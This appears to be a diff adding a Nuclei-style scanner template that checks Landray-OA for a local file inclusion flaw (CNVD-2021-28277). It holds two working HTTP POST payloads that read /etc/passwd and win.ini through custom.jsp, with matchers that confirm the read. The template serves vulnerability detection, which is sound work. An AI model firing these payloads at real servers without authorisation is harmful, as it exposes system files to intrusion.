@@ -1,0 +1,53 @@
+id: CNVD-2021-28277
+name: Landray-OA - Local File Inclusion
+author: pikpikcu,daffainfo
+severity: high
+description: Landray-OA is susceptible to local file inclusion.
+tags:
+- cnvd
+- cnvd2021
+- landray
+- lfi
+- vuln
+- nuclei
+references:
+- https://www.aisoutu.com/a/1432457
+- https://mp.weixin.qq.com/s/TkUZXKgfEOVqoHKBr3kNdw
+info:
+  cwe-id: CWE-22
+  cvss-score: 8.6
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:N/A:N
+  imported-from: nuclei
+requests:
+- raw:
+  - 'POST /sys/ui/extend/varkind/custom.jsp HTTP/1.1
+
+    Host: {{Host}}
+
+    Accept: */*
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    var={"body":{"file":"file:///etc/passwd"}}'
+  - 'POST /sys/ui/extend/varkind/custom.jsp HTTP/1.1
+
+    Host: {{Host}}
+
+    Accept: */*
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    var={"body":{"file":"file:///c://windows/win.ini"}}'
+  redirects: false
+  stop-at-first-match: true
+  matchers-condition: and
+  matchers:
+  - type: regex
+    regex:
+    - (?-ms:root:.*:0:0:)
+    - (?-ms:for 16-bit app support)
+  - type: status
+    status:
+    - 200
